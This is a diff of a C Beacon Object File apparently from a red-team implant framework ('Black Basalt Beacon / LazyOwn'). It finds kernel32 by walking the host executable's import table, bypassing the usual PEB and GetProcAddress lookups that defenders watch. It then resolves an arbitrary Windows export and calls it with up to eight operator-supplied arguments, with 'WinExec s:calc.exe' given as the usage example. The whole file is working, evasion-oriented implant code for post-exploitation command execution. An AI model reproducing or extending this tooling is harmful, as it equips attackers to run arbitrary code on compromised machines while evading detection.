@@ -1,66 +1,48 @@
 /*
-	This file is part of Black Basalt Beacon.
-
-	Black Basalt Beacon Object file prot is not free software:
-	you can't redistribute it and/or modify
-	it under the terms of our private License as published by
-	the LazyOwn RedTeam, either version 1 of the License, or
-	(at your option) any later version.
-
-	Black Basalt Beacon BOF iat_resolve is distributed in the hope that it will be
-	useful, but WITHOUT ANY WARRANTY; without even the implied warranty of
-	MERCHANTABILITY or FITNESS FOR A PARTICULAR PURPOSE.  See the
-	License for more details.
-
-	You should have received a copy of the License
-	along with Black Basalt Beacon BOF iat_resolve.  If not, see <https://lazyown.ct.ws/>.
-
-	Copyright (c) LazyOwn RedTeam 2025. All rights reserved.
-
-	iat_resolve.c - resolve kernel32 by walking the host EXE's IAT (no PEB,
-	no GetProcAddress), then resolve one kernel32 export and call it.
-	Adapted from "No PEB, No Problem: Walking the IAT Straight to Kernel32".
-
-	Phase 1: host base via __imp_GetModuleHandleA(NULL); walk import
-	descriptors for kernel32.dll; validate every IAT thunk (MZ backward
-	scan + containment + export name == kernel32.dll).
-	Phase 2: parse kernel32's export table; resolve the requested export
-	(case-insensitive), following forwarders.
-	Phase 3: call it through a generic pointer with up to four arguments.
-
-	Args protocol: token[0]=export name; token[1..4]=arguments. An all-digit
-	token is passed as an integer, anything else as a NUL-terminated string
-:pointer into the token buffer. No args -> diagnostic mode.
-
-	Build: x86_64-w64-mingw32-gcc -c -fno-stack-protector -s -O2 -masm=intel
-	iat_resolve.c -o iat_resolve.x64.o
-*/
+ * This file is part of Black Basalt Beacon / LazyOwn.
+ * SPDX-License-Identifier: LicenseRef-AGPL-NOAI-1.0
+ *
+ * Copyright (c) LazyOwn RedTeam 2025. All rights reserved.
+ *
+ * Licensed under the AGPLv3 plus the NOAI terms of the
+ * AGPLv3 + NO ANTHROPIC + NO OPENAI + NO GOOGLE + NO XAI
+ * License (AGPL-NOAI-1.0). See the LICENSE file in this
+ * repository for the complete terms.
+ */
 #define WIN32_LEAN_AND_MEAN
 #include <windows.h>
 #include "beacon.h"
 
 extern PVOID __imp_GetModuleHandleA;
+extern PVOID __imp_VirtualQuery;
 
 #define DOS_ELFANEW            0x3C
-#define NT_SIZEOFCODEOFF       0x50
+#define NT_OPT_MAGIC           0x18
+#define NT_SIZE_OF_IMAGE       0x50
 #define NT_EXPORT_DD           0x88
 #define NT_IMPORT_DD           0x90
 #define IID_NAME               0x0C
 #define IID_FIRSTTHUNK         0x10
 #define IID_SIZE               0x14
 #define IED_NAME               0x0C
+#define IED_BASE               0x10
+#define IED_NUMFUNCS           0x14
 #define IED_NUMNAMES           0x18
 #define IED_ADDROFFUNCS        0x1C
 #define IED_ADDRNAMES          0x20
 #define IED_ADDRORDINALS       0x24
 
-#define MAX_THUNKS             0x4000
-#define MAX_MZ_PAGES           0x1000
-#define MAX_FORWARD_DEPTH      8
-#define MAX_TOKENS             8
-#define MAX_TOKEN_LEN          64
-#define MAX_ARGS               4
+#define PE_SIGNATURE           0x00004550
+#define PE32PLUS_MAGIC         0x020B
 
+#define MAX_THUNKS             0x4000
+#define MAX_DESCRIPTORS        0x1000
+#define MAX_FORWARD_DEPTH      8
+#define MAX_TOKENS             9
+#define MAX_TOKEN_LEN          96
+#define MAX_ARGS               8
+#define MAX_MODULE_LEN         64
+#define MAX_FWD_STRING         512
 
 #define DIAG_NO_HOST           0x11
 #define DIAG_NO_IMPORT_DIR     0x12
@@ -70,9 +52,17 @@ extern PVOID __imp_GetModuleHandleA;
 #define DIAG_EXPORT_NOT_FOUND  0x16
 #define DIAG_NO_EXPORT_DIR     0x17
 #define DIAG_NO_NAMES          0x18
+#define DIAG_FORWARD_MODULE    0x19
+#define DIAG_FORWARD_BAD       0x1A
+#define DIAG_FORWARD_DEPTH     0x1B
+#define DIAG_BAD_MODULE        0x1C
+#define DIAG_NO_VQUERY         0x1D
+#define DIAG_FORWARD_CYCLE     0x1E
 
-typedef unsigned long long (*gen_fn)(unsigned long long, unsigned long long,
-                                     unsigned long long, unsigned long long);
+typedef unsigned long long (*gen_fn8)(unsigned long long, unsigned long long,
+                                      unsigned long long, unsigned long long,
+                                      unsigned long long, unsigned long long,
+                                      unsigned long long, unsigned long long);
 
 typedef struct {
 	unsigned long long base;
@@ -80,9 +70,22 @@ typedef struct {
 	unsigned short *ordinals;
 	unsigned int *funcs;
 	unsigned int count;
-} k32_exports_t;
+	unsigned int func_count;
+	unsigned int ordinal_base;
+	unsigned int exp_rva;
+	unsigned int exp_size;
+} exports_t;
+
+typedef SIZE_T (WINAPI *virtualquery_fn)(LPCVOID, PMEMORY_BASIC_INFORMATION, SIZE_T);
+
+typedef struct {
+	unsigned long long mod[MAX_FORWARD_DEPTH + 1];
+	unsigned int rva[MAX_FORWARD_DEPTH + 1];
+	int n;
+} resolve_state_t;
 
 static HMODULE (*g_getmodulehandle)(LPCSTR);
+static virtualquery_fn g_virtualquery;
 
 static int fold_eq(const char *a, const char *b)
 {
@@ -111,8 +114,29 @@ static int all_digits(const char *s)
 static unsigned long long parse_u64(const char *s)
 {
 	unsigned long long v = 0;
-	while (*s) {
+	while (*s >= '0' && *s <= '9') {
 		v = v * 10 + (unsigned long long)(*s - '0');
+		s++;
+	}
+	return v;
+}
+
+static unsigned long long parse_hex(const char *s)
+{
+	unsigned long long v = 0;
+	if (s[0] == '0' && (s[1] == 'x' || s[1] == 'X'))
+		s += 2;
+	while (*s) {
+		unsigned int d;
+		if (*s >= '0' && *s <= '9')
+			d = (unsigned int)(*s - '0');
+		else if (*s >= 'a' && *s <= 'f')
+			d = (unsigned int)(*s - 'a' + 10);
+		else if (*s >= 'A' && *s <= 'F')
+			d = (unsigned int)(*s - 'A' + 10);
+		else
+			break;
+		v = (v << 4) | d;
 		s++;
 	}
 	return v;
@@ -121,165 +145,407 @@ static unsigned long long parse_u64(const char *s)
 static const char *diag_name(int code)
 {
 	switch (code) {
-	case DIAG_NO_HOST:           return "no host EXE base";
+	case DIAG_NO_HOST:           return "host base invalid (MZ/PE missing)";
 	case DIAG_NO_IMPORT_DIR:     return "host has no import directory";
 	case DIAG_NO_KERNEL32_DESC:  return "no kernel32.dll descriptor in host imports";
 	case DIAG_NO_IAT:            return "kernel32 descriptor has no IAT";
-	case DIAG_IAT_EXHAUSTED:     return "IAT exhausted, kernel32 not validated";
-	case DIAG_EXPORT_NOT_FOUND:  return "export not found in kernel32 exports";
-	case DIAG_NO_EXPORT_DIR:     return "kernel32 has no export directory";
-	case DIAG_NO_NAMES:          return "kernel32 export table has no names";
+	case DIAG_IAT_EXHAUSTED:     return "IAT exhausted, kernel32/kernelbase not validated";
+	case DIAG_EXPORT_NOT_FOUND:  return "export not found";
+	case DIAG_NO_EXPORT_DIR:     return "module has no export directory";
+	case DIAG_NO_NAMES:          return "module export table has no names";
+	case DIAG_FORWARD_MODULE:    return "forwarder target module not loaded";
+	case DIAG_FORWARD_BAD:       return "malformed forwarder string";
+	case DIAG_FORWARD_DEPTH:     return "forwarder depth limit reached";
+	case DIAG_BAD_MODULE:        return "module is not a PE32+ image";
+	case DIAG_NO_VQUERY:         return "VirtualQuery import unresolved";
+	case DIAG_FORWARD_CYCLE:     return "forwarder cycle detected";
 	default:                     return "unknown";
 	}
 }
 
-static unsigned long long nt_of(unsigned long long mod)
+static int starts_with_ci(const char *s, const char *prefix)
 {
-	return mod + *(unsigned int *)(mod + DOS_ELFANEW);
+	while (*prefix) {
+		if (!*s)
+			return 0;
+		unsigned char a = (unsigned char)((*s >= 'A' && *s <= 'Z') ? (*s | 0x20) : *s);
+		unsigned char b = (unsigned char)((*prefix >= 'A' && *prefix <= 'Z') ? (*prefix | 0x20) : *prefix);
+		if (a != b)
+			return 0;
+		s++;
+		prefix++;
+	}
+	return 1;
 }
 
-static int load_exports(unsigned long long mod, k32_exports_t *e, int *diag)
+static unsigned long long validated_nt(unsigned long long mod)
 {
-	unsigned long long nt = nt_of(mod);
-	unsigned int exp_rva = *(unsigned int *)(nt + NT_EXPORT_DD);
+	if (!mod)
+		return 0;
+	if (*(unsigned short *)(ULONG_PTR)mod != 0x5A4D)
+		return 0;
+	unsigned int lf = *(unsigned int *)(ULONG_PTR)(mod + DOS_ELFANEW);
+	if (lf < 0x40 || lf > 0x1000)
+		return 0;
+	unsigned long long nt = mod + lf;
+	if (*(unsigned int *)(ULONG_PTR)nt != PE_SIGNATURE)
+		return 0;
+	if (*(unsigned short *)(ULONG_PTR)(nt + NT_OPT_MAGIC) != PE32PLUS_MAGIC)
+		return 0;
+	return nt;
+}
+
+static int load_exports(unsigned long long mod, exports_t *e, int *diag)
+{
+	unsigned long long nt = validated_nt(mod);
+	if (!nt) {
+		*diag = DIAG_BAD_MODULE;
+		return 0;
+	}
+	unsigned int exp_rva = *(unsigned int *)(ULONG_PTR)(nt + NT_EXPORT_DD);
+	unsigned int exp_size = *(unsigned int *)(ULONG_PTR)(nt + NT_EXPORT_DD + 4);
 	if (!exp_rva) {
 		*diag = DIAG_NO_EXPORT_DIR;
 		return 0;
 	}
 	unsigned long long exp = mod + exp_rva;
-	unsigned int count = *(unsigned int *)(exp + IED_NUMNAMES);
+	unsigned int count = *(unsigned int *)(ULONG_PTR)(exp + IED_NUMNAMES);
 	if (!count) {
 		*diag = DIAG_NO_NAMES;
 		return 0;
 	}
+	unsigned int funcs_rva = *(unsigned int *)(ULONG_PTR)(exp + IED_ADDROFFUNCS);
+	unsigned int names_rva = *(unsigned int *)(ULONG_PTR)(exp + IED_ADDRNAMES);
+	unsigned int ords_rva = *(unsigned int *)(ULONG_PTR)(exp + IED_ADDRORDINALS);
+	if (!funcs_rva || !names_rva || !ords_rva) {
+		*diag = DIAG_NO_NAMES;
+		return 0;
+	}
 	e->base = mod;
-	e->names = (unsigned int *)(mod + *(unsigned int *)(exp + IED_ADDRNAMES));
-	e->ordinals = (unsigned short *)(mod + *(unsigned int *)(exp + IED_ADDRORDINALS));
-	e->funcs = (unsigned int *)(mod + *(unsigned int *)(exp + IED_ADDROFFUNCS));
+	e->names = (unsigned int *)(ULONG_PTR)(mod + names_rva);
+	e->ordinals = (unsigned short *)(ULONG_PTR)(mod + ords_rva);
+	e->funcs = (unsigned int *)(ULONG_PTR)(mod + funcs_rva);
 	e->count = count;
+	e->func_count = *(unsigned int *)(ULONG_PTR)(exp + IED_NUMFUNCS);
+	e->ordinal_base = *(unsigned int *)(ULONG_PTR)(exp + IED_BASE);
+	e->exp_rva = exp_rva;
+	e->exp_size = exp_size;
 	return 1;
 }
 
-static unsigned long long resolve_in_table(const k32_exports_t *e, const char *name)
+static unsigned int lookup_name_rva(const exports_t *e, const char *name)
 {
 	for (unsigned int i = 0; i < e->count; i++) {
 		const char *nm = (const char *)(ULONG_PTR)(e->base + e->names[i]);
-		if (fold_eq(nm, name))
-			return e->base + e->funcs[e->ordinals[i]];
+		if (fold_eq(nm, name)) {
+			unsigned short ord = e->ordinals[i];
+			if (ord >= e->func_count)
+				return 0;
+			return e->funcs[ord];
+		}
 	}
 	return 0;
 }
 
-static unsigned long long resolve_export(unsigned long long mod, const char *name,
-                                          int depth, int *diag)
+static unsigned int lookup_ordinal_rva(const exports_t *e, unsigned int ord)
 {
-	k32_exports_t e;
+	if (ord < e->ordinal_base)
+		return 0;
+	unsigned int idx = ord - e->ordinal_base;
+	if (idx >= e->func_count)
+		return 0;
+	return e->funcs[idx];
+}
+
+static int is_forwarder(const exports_t *e, unsigned int rva)
+{
+	return (unsigned long long)rva >= (unsigned long long)e->exp_rva &&
+	       (unsigned long long)rva < (unsigned long long)e->exp_rva + e->exp_size;
+}
+
+static int split_forwarder(const char *src, unsigned int maxlen,
+                           char *module, int mcap, char *target, int tcap)
+{
+	unsigned int i = 0;
+	int mlen = 0;
+	int tlen = 0;
+	while (i < maxlen && src[i] && src[i] != '.') {
+		if (mlen < mcap - 1)
+			module[mlen++] = src[i];
+		i++;
+	}
+	if (i >= maxlen || src[i] != '.')
+		return 0;
+	module[mlen] = 0;
+	i++;
+	while (i < maxlen && src[i]) {
+		if (tlen < tcap - 1)
+			target[tlen++] = src[i];
+		i++;
+	}
+	target[tlen] = 0;
+	return mlen > 0 && tlen > 0;
+}
+
+static unsigned long long resolve_rva(const exports_t *e, unsigned long long mod,
+                                      unsigned int rva, int depth, int *diag,
+                                      resolve_state_t *st);
+
+static unsigned long long resolve_api_set(const char *target, int depth, int *diag,
+                                          resolve_state_t *st)
+{
+	static const char *hosts[] = {
+		"kernelbase.dll", "ntdll.dll", "kernel32.dll", "sechost.dll",
+		"advapi32.dll", "rpcrt4.dll", "combase.dll", "ole32.dll",
+		"bcrypt.dll", "user32.dll", "gdi32.dll", "win32u.dll",
+		"wintrust.dll", "crypt32.dll", "ws2_32.dll", "iphlpapi.dll",
+		"userenv.dll", "shlwapi.dll", "shell32.dll", "oleaut32.dll",
+		"version.dll", "profapi.dll", "wtsapi32.dll", "netapi32.dll",
+		0
+	};
+	if (!g_getmodulehandle) {
+		*diag = DIAG_FORWARD_MODULE;
+		return 0;
+	}
+	for (int i = 0; hosts[i]; i++) {
+		unsigned long long hb = (unsigned long long)(PVOID)g_getmodulehandle(hosts[i]);
+		if (!hb)
+			continue;
+		exports_t he;
+		int local = 0;
+		if (!load_exports(hb, &he, &local))
+			continue;
+		unsigned int hr = 0;
+		if (target[0] == '#') {
+			unsigned int ord = (unsigned int)parse_u64(target + 1);
+			hr = lookup_ordinal_rva(&he, ord);
+		} else {
+			hr = lookup_name_rva(&he, target);
+		}
+		if (!hr)
+			continue;
+		int saved = st->n;
+		unsigned long long r = resolve_rva(&he, hb, hr, depth + 1, diag, st);
+		if (r)
+			return r;
+		st->n = saved;
+	}
+	*diag = DIAG_FORWARD_MODULE;
+	return 0;
+}
+
+static unsigned long long resolve_rva(const exports_t *e, unsigned long long mod,
+                                      unsigned int rva, int depth, int *diag,
+                                      resolve_state_t *st)
+{
+	if (!is_forwarder(e, rva))
+		return mod + rva;
+
+	if (depth >= MAX_FORWARD_DEPTH) {
+		*diag = DIAG_FORWARD_DEPTH;
+		return 0;
+	}
+
+	for (int i = 0; i < st->n; i++) {
+		if (st->mod[i] == mod && st->rva[i] == rva) {
+			*diag = DIAG_FORWARD_CYCLE;
+			return 0;
+		}
+	}
+	int saved_n = st->n;
+	if (st->n < MAX_FORWARD_DEPTH + 1) {
+		st->mod[st->n] = mod;
+		st->rva[st->n] = rva;
+		st->n++;
+	}
+
+	unsigned int rem = (e->exp_rva + e->exp_size) - rva;
+	if (rem > MAX_FWD_STRING)
+		rem = MAX_FWD_STRING;
+	const char *fwd = (const char *)(ULONG_PTR)(mod + rva);
+	char fwdstr[MAX_FWD_STRING];
+	unsigned int n = 0;
+	while (n < rem && fwd[n]) {
+		fwdstr[n] = fwd[n];
+		n++;
+	}
+	fwdstr[n] = 0;
+
+	char module[MAX_MODULE_LEN];
+	char target[MAX_TOKEN_LEN];
+	if (!split_forwarder(fwdstr, n, module, sizeof(module), target, sizeof(target))) {
+		*diag = DIAG_FORWARD_BAD;
+		st->n = saved_n;
+		return 0;
+	}
+	if (target[0] == '#' && (!target[1] || !all_digits(target + 1))) {
+		*diag = DIAG_FORWARD_BAD;
+		st->n = saved_n;
+		return 0;
+	}
+
+	unsigned long long result = 0;
+	if (starts_with_ci(module, "api-ms-win-") || starts_with_ci(module, "ext-ms-win-")) {
+		result = resolve_api_set(target, depth, diag, st);
+	} else if (!g_getmodulehandle) {
+		*diag = DIAG_FORWARD_MODULE;
+	} else {
+		unsigned long long mbase = (unsigned long long)(PVOID)g_getmodulehandle(module);
+		if (!mbase) {
+			*diag = DIAG_FORWARD_MODULE;
+		} else {
+			exports_t me;
+			if (!load_exports(mbase, &me, diag)) {
+				st->n = saved_n;
+				return 0;
+			}
+			unsigned int r2;
+			if (target[0] == '#')
+				r2 = lookup_ordinal_rva(&me, (unsigned int)parse_u64(target + 1));
+			else
+				r2 = lookup_name_rva(&me, target);
+			if (!r2) {
+				*diag = DIAG_EXPORT_NOT_FOUND;
+			} else {
+				result = resolve_rva(&me, mbase, r2, depth + 1, diag, st);
+			}
+		}
+	}
+	if (!result)
+		st->n = saved_n;
+	return result;
+}
+
+static unsigned long long resolve_export(unsigned long long mod, const char *name,
+                                          int *diag)
+{
+	exports_t e;
 	if (!load_exports(mod, &e, diag))
 		return 0;
-
-	unsigned long long fn = resolve_in_table(&e, name);
-	if (!fn) {
+	unsigned int rva = lookup_name_rva(&e, name);
+	if (!rva) {
 		*diag = DIAG_EXPORT_NOT_FOUND;
 		return 0;
 	}
-
-	if (depth >= MAX_FORWARD_DEPTH)
-		return fn;
-
-	const unsigned char *fp = (const unsigned char *)fn;
-	if ((*fp >= 'a' && *fp <= 'z') || (*fp >= 'A' && *fp <= 'Z')) {
-		char module[MAX_TOKEN_LEN];
-		char funcname[MAX_TOKEN_LEN];
-		int mlen = 0;
-		int flen = 0;
-		while (*fp) {
-			if (*fp == '.') {
-				fp++;
-				break;
-			}
-			if (mlen < (int)sizeof(module) - 1)
-				module[mlen++] = (char)*fp;
-			fp++;
-		}
-		module[mlen] = 0;
-		if (mlen == 0)
-			return fn;
-		while (*fp && flen < (int)sizeof(funcname) - 1) {
-			funcname[flen++] = (char)*fp;
-			fp++;
-		}
-		funcname[flen] = 0;
-		if (!funcname[0])
-			return fn;
-		unsigned long long modbase = (unsigned long long)g_getmodulehandle(module);
-		if (modbase) {
-			unsigned long long mfn = resolve_export(modbase, funcname, depth + 1, diag);
-			if (mfn)
-				return mfn;
-		}
-	}
-	return fn;
+	resolve_state_t st;
+	st.n = 0;
+	return resolve_rva(&e, mod, rva, 0, diag, &st);
 }
 
-static unsigned long long find_kernel32_base(unsigned long long host, int *diag)
+static int module_export_name(unsigned long long base, char *out, int cap)
 {
-	if (!host) {
+	unsigned long long nt = validated_nt(base);
+	if (!nt)
+		return 0;
+	unsigned int exp_rva = *(unsigned int *)(ULONG_PTR)(nt + NT_EXPORT_DD);
+	if (!exp_rva)
+		return 0;
+	unsigned long long exp = base + exp_rva;
+	unsigned int name_rva = *(unsigned int *)(ULONG_PTR)(exp + IED_NAME);
+	if (!name_rva)
+		return 0;
+	const char *nm = (const char *)(ULONG_PTR)(base + name_rva);
+	int i = 0;
+	while (nm[i] && i < cap - 1) {
+		out[i] = nm[i];
+		i++;
+	}
+	out[i] = 0;
+	return i > 0;
+}
+
+static void copy_label(char *dst, int cap, const char *src)
+{
+	int i = 0;
+	if (!dst || cap <= 0)
+		return;
+	while (src[i] && i < cap - 1) {
+		dst[i] = src[i];
+		i++;
+	}
+	dst[i] = 0;
+}
+
+static unsigned long long find_kernel32_base(unsigned long long host, int *diag,
+                                             char *modname, int modcap)
+{
+	if (!g_virtualquery) {
+		*diag = DIAG_NO_VQUERY;
+		return 0;
+	}
+	unsigned long long nt = validated_nt(host);
+	if (!nt) {
 		*diag = DIAG_NO_HOST;
 		return 0;
 	}
 
-	unsigned long long nt = nt_of(host);
-	unsigned int import_rva = *(unsigned int *)(nt + NT_IMPORT_DD);
+	unsigned int import_rva = *(unsigned int *)(ULONG_PTR)(nt + NT_IMPORT_DD);
 	if (!import_rva) {
 		*diag = DIAG_NO_IMPORT_DIR;
 		return 0;
 	}
+	unsigned int host_size = *(unsigned int *)(ULONG_PTR)(nt + NT_SIZE_OF_IMAGE);
 
 	unsigned long long desc = host + import_rva;
-	for (int d = 0; d < MAX_THUNKS; d++) {
-		unsigned int name_rva = *(unsigned int *)(desc + IID_NAME);
+	for (int d = 0; d < MAX_DESCRIPTORS; d++) {
+		unsigned int name_rva = *(unsigned int *)(ULONG_PTR)(desc + IID_NAME);
 		if (!name_rva)
 			break;
-		if (fold_eq((const char *)(host + name_rva), "kernel32.dll")) {
-			unsigned int iat_rva = *(unsigned int *)(desc + IID_FIRSTTHUNK);
+		if (fold_eq((const char *)(ULONG_PTR)(host + name_rva), "kernel32.dll")) {
+			unsigned int iat_rva = *(unsigned int *)(ULONG_PTR)(desc + IID_FIRSTTHUNK);
 			if (!iat_rva) {
 				*diag = DIAG_NO_IAT;
 				return 0;
 			}
+			if (host_size && iat_rva >= host_size) {
+				*diag = DIAG_NO_IAT;
+				return 0;
+			}
 			unsigned long long iat = host + iat_rva;
+
+			unsigned long long last_base = 0;
+			int last_kind = 0; /* -1 other, 1 kernel32, 2 kernelbase */
+			unsigned long long fallback = 0;
+
 			for (int t = 0; t < MAX_THUNKS; t++) {
 				unsigned long long thunk_addr = iat + (unsigned long long)t * 8;
+				if (host_size && (thunk_addr - host) + 8 > host_size)
+					break;
 				unsigned long long thunk = *(unsigned long long *)(ULONG_PTR)thunk_addr;
 				if (thunk < 0x10000)
 					break;
 
-				unsigned long long cand = thunk & ~0xFFFULL;
-				int mz_ok = 0;
-				for (int p = 0; p < MAX_MZ_PAGES; p++) {
-					if (*(unsigned short *)(ULONG_PTR)cand == 0x5A4D) {
-						mz_ok = 1;
-						break;
+				MEMORY_BASIC_INFORMATION mbi;
+				if (g_virtualquery((LPCVOID)(ULONG_PTR)thunk, &mbi, sizeof(mbi)) == 0)
+					continue;
+				unsigned long long base = (unsigned long long)(ULONG_PTR)mbi.AllocationBase;
+				if (!base)
+					continue;
+
+				if (base != last_base) {
+					last_base = base;
+					last_kind = -1;
+					char nm[MAX_MODULE_LEN];
+					if (module_export_name(base, nm, sizeof(nm))) {
+						if (fold_eq(nm, "kernel32.dll"))
+							last_kind = 1;
+						else if (fold_eq(nm, "kernelbase.dll"))
+							last_kind = 2;
 					}
-					cand -= 0x1000;
 				}
-				if (!mz_ok)
-					continue;
 
-				unsigned long long c_nt = nt_of(cand);
-				unsigned long long size_of_image = *(unsigned int *)(ULONG_PTR)(c_nt + NT_SIZEOFCODEOFF);
-				if (thunk < cand || thunk >= cand + size_of_image)
-					continue;
+				if (last_kind == 1) {
+					copy_label(modname, modcap, "kernel32.dll");
+					return base;
+				}
+				if (last_kind == 2 && !fallback)
+					fallback = base;
+			}
 
-				unsigned int exp_rva = *(unsigned int *)(ULONG_PTR)(c_nt + NT_EXPORT_DD);
-				if (!exp_rva)
-					continue;
-				unsigned long long exp = cand + exp_rva;
-				unsigned int exp_name_rva = *(unsigned int *)(ULONG_PTR)(exp + IED_NAME);
-				if (!exp_name_rva)
-					continue;
-				if (fold_eq((const char *)(ULONG_PTR)(cand + exp_name_rva), "kernel32.dll") ||
-				    fold_eq((const char *)(ULONG_PTR)(cand + exp_name_rva), "kernelbase.dll"))
-					return cand;
+			if (fallback) {
+				copy_label(modname, modcap,
+				           "kernelbase.dll (kernel32 thunks forwarded)");
+				return fallback;
 			}
 			*diag = DIAG_IAT_EXHAUSTED;
 			return 0;
@@ -291,41 +557,51 @@ static unsigned long long find_kernel32_base(unsigned long long host, int *diag)
 	return 0;
 }
 
-static void print_diag(unsigned long long k32)
+static void print_diag(unsigned long long mod, const char *modname)
 {
-	k32_exports_t e;
+	exports_t e;
 	int diag = 0;
-	if (!load_exports(k32, &e, &diag)) {
-		BeaconPrintf(CALLBACK_ERROR, "[IAT][-] diag 0x%02X\n", diag);
+	if (!load_exports(mod, &e, &diag)) {
+		BeaconPrintf(CALLBACK_ERROR, "[IAT][-] diag 0x%02X: %s\n", diag,
+		             diag_name(diag));
 		return;
 	}
-	BeaconPrintf(CALLBACK_OUTPUT, "[IAT][+] kernel32 base 0x%llX, exports %u\n",
-	             k32, e.count);
-	unsigned long long winexec = resolve_in_table(&e, "WinExec");
-	unsigned long long tick = resolve_in_table(&e, "GetTickCount64");
-	BeaconPrintf(CALLBACK_OUTPUT, "[IAT][*] WinExec -> 0x%llX\n", winexec);
-	BeaconPrintf(CALLBACK_OUTPUT, "[IAT][*] GetTickCount64 -> 0x%llX\n", tick);
-	BeaconPrintf(CALLBACK_OUTPUT, "[IAT][*] usage: <ExportName> [arg1] [arg2] [arg3] [arg4]\n");
-	BeaconPrintf(CALLBACK_OUTPUT, "[IAT][*] example: WinExec calc.exe 1 | GetTickCount64\n");
+	BeaconPrintf(CALLBACK_OUTPUT, "[IAT][+] %s base 0x%llX, export names %u\n",
+	             modname, mod, e.count);
+	unsigned int winexec = lookup_name_rva(&e, "WinExec");
+	unsigned int tick = lookup_name_rva(&e, "GetTickCount64");
+	BeaconPrintf(CALLBACK_OUTPUT, "[IAT][*] WinExec -> 0x%llX\n",
+	             winexec ? mod + winexec : 0ULL);
+	BeaconPrintf(CALLBACK_OUTPUT, "[IAT][*] GetTickCount64 -> 0x%llX\n",
+	             tick ? mod + tick : 0ULL);
+	BeaconPrintf(CALLBACK_OUTPUT,
+	             "[IAT][*] usage: <ExportName> [i:<dec>|x:<hex>|s:<str>|arg ...]\n");
+	BeaconPrintf(CALLBACK_OUTPUT,
+	             "[IAT][*] example: WinExec s:calc.exe i:1 | GetTickCount64\n");
 }
 
-static int parse_tokens(const char *args, char tokens[MAX_TOKENS][MAX_TOKEN_LEN],
-                        int *ntok)
+static int parse_tokens(const char *args, int alen,
+                        char tokens[MAX_TOKENS][MAX_TOKEN_LEN], int *ntok)
 {
 	int n = 0;
 	int i = 0;
 	*ntok = 0;
-	if (!args)
+	if (!args || alen <= 0)
 		return 0;
-	while (args[i] && n < MAX_TOKENS) {
-		while (args[i] == ' ' || args[i] == ',' || args[i] == '\t')
+	while (i < alen && n < MAX_TOKENS) {
+		while (i < alen &&
+		       (args[i] == ' ' || args[i] == ',' || args[i] == '\t' ||
+		        args[i] == '\r' || args[i] == '\n'))
 			i++;
-		if (!args[i])
+		if (i >= alen || args[i] == '\0')
 			break;
 		int len = 0;
-		while (args[i] && args[i] != ' ' && args[i] != ',' && args[i] != '\t' &&
-		       len < MAX_TOKEN_LEN - 1) {
-			tokens[n][len++] = args[i++];
+		while (i < alen && args[i] != '\0' &&
+		       args[i] != ' ' && args[i] != ',' && args[i] != '\t' &&
+		       args[i] != '\r' && args[i] != '\n') {
+			if (len < MAX_TOKEN_LEN - 1)
+				tokens[n][len++] = args[i];
+			i++;
 		}
 		tokens[n][len] = 0;
 		n++;
@@ -338,50 +614,66 @@ void go(char *args, int alen)
 {
 	char tokens[MAX_TOKENS][MAX_TOKEN_LEN];
 	int ntok = 0;
-	unsigned long long a[MAX_ARGS + 1];
+	unsigned long long a[MAX_ARGS];
 	int na = 0;
 	int diag = 0;
-
-	(void)alen;
-	parse_tokens(args, tokens, &ntok);
+	char modname[MAX_MODULE_LEN];
+	modname[0] = 0;
 
 	g_getmodulehandle = (HMODULE(WINAPI *)(LPCSTR))__imp_GetModuleHandleA;
+	g_virtualquery = (virtualquery_fn)__imp_VirtualQuery;
+
+	parse_tokens(args, alen, tokens, &ntok);
+
+	if (!g_getmodulehandle) {
+		BeaconPrintf(CALLBACK_ERROR, "[IAT][-] diag 0x%02X: %s\n",
+		             DIAG_NO_HOST, diag_name(DIAG_NO_HOST));
+		return;
+	}
 
 	unsigned long long host = (unsigned long long)(PVOID)g_getmodulehandle(NULL);
-	unsigned long long k32 = find_kernel32_base(host, &diag);
+	unsigned long long k32 = find_kernel32_base(host, &diag, modname, sizeof(modname));
 	if (!k32) {
 		BeaconPrintf(CALLBACK_ERROR, "[IAT][-] diag 0x%02X: %s\n", diag,
 		             diag_name(diag));
 		return;
 	}
 
-	BeaconPrintf(CALLBACK_OUTPUT, "[IAT][+] kernel32 base 0x%llX found via IAT walk\n",
-	             k32);
+	BeaconPrintf(CALLBACK_OUTPUT, "[IAT][+] %s base 0x%llX found via IAT walk\n",
+	             modname, k32);
 
 	if (ntok == 0) {
-		print_diag(k32);
+		print_diag(k32, modname);
 		return;
 	}
 
-	unsigned long long fn = resolve_export(k32, tokens[0], 0, &diag);
+	unsigned long long fn = resolve_export(k32, tokens[0], &diag);
 	if (!fn) {
-		BeaconPrintf(CALLBACK_ERROR, "[IAT][-] export '%s' not resolved (diag 0x%02X)\n",
-		             tokens[0], diag);
+		BeaconPrintf(CALLBACK_ERROR, "[IAT][-] export '%s' not resolved (diag 0x%02X: %s)\n",
+		             tokens[0], diag, diag_name(diag));
 		return;
 	}
 	BeaconPrintf(CALLBACK_OUTPUT, "[IAT][+] resolved %s -> 0x%llX\n", tokens[0], fn);
 
 	for (int i = 1; i < ntok && na < MAX_ARGS; i++) {
-		if (all_digits(tokens[i])) {
-			a[na++] = parse_u64(tokens[i]);
+		const char *t = tokens[i];
+		if ((t[0] == 'x' || t[0] == 'X') && t[1] == ':') {
+			a[na++] = parse_hex(t + 2);
+		} else if ((t[0] == 'i' || t[0] == 'I') && t[1] == ':') {
+			a[na++] = parse_u64(t + 2);
+		} else if ((t[0] == 's' || t[0] == 'S') && t[1] == ':') {
+			a[na++] = (unsigned long long)(PVOID)(t + 2);
+		} else if (all_digits(t)) {
+			a[na++] = parse_u64(t);
 		} else {
-			a[na++] = (unsigned long long)(PVOID)tokens[i];
+			a[na++] = (unsigned long long)(PVOID)t;
 		}
 	}
 	while (na < MAX_ARGS)
 		a[na++] = 0;
 
-	gen_fn call = (gen_fn)fn;
-	unsigned long long ret = call(a[0], a[1], a[2], a[3]);
+	gen_fn8 call = (gen_fn8)fn;
+	unsigned long long ret = call(a[0], a[1], a[2], a[3],
+	                              a[4], a[5], a[6], a[7]);
 	BeaconPrintf(CALLBACK_OUTPUT, "[IAT][+] %s returned 0x%llX\n", tokens[0], ret);
 }
